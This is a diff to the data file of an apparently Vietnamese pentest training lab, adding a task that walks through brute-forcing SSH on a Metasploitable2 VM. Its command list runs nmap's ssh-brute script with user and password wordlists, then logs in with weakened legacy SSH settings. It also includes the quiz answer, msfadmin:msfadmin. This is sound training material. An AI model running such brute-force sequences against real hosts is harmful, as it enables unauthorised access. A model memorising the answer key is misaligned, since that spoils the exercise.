@@ -249,6 +249,25 @@ window.LabData.SCENARIOS = {
     placeholder: "VD: -sT -Pn",
     answers: ["-st -pn", "-st", "tcp connect", "-pn -st"],
     hint: "SOCKS5 chỉ chuyển tiếp luồng TCP nên cần dùng TCP Connect scan (-sT) kết hợp bỏ qua ping (-Pn)."
+  },
+  ssh_brute_msf: {
+    id: "ssh_brute_msf",
+    name: "Task 14: Dò mật khẩu SSH (ssh-brute) & Đăng nhập Metasploitable2",
+    description: "Kiểm tra kết nối, quét OpenSSH 4.7p1 (Port 22), dò mật khẩu bằng Nmap NSE ssh-brute tìm ra msfadmin:msfadmin và mở phiên SSH tương tác tới 192.168.56.104",
+    targetNode: "win7",
+    commands: [
+      "ping -c 3 192.168.56.104",
+      "nmap -sV -p 22 192.168.56.104",
+      "nmap -p 22 --script ssh-brute --script-args userdb=/home/kali/my_users.txt,passdb=/home/kali/my_pass.txt 192.168.56.104",
+      "ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedKeyTypes=+ssh-rsa -o MACs=+hmac-sha1,hmac-md5 msfadmin@192.168.56.104",
+      "id",
+      "netstat -tlpn",
+      "exit"
+    ],
+    question: "Cặp thông tin đăng nhập (username:password) hợp lệ tìm được qua Nmap ssh-brute là gì?",
+    placeholder: "VD: user:pass",
+    answers: ["msfadmin:msfadmin", "msfadmin / msfadmin", "msfadmin"],
+    hint: "Chạy lệnh 'nmap -p 22 --script ssh-brute ... 192.168.56.104' và xem dòng Valid credentials trong mục Accounts."
   }
 };
 
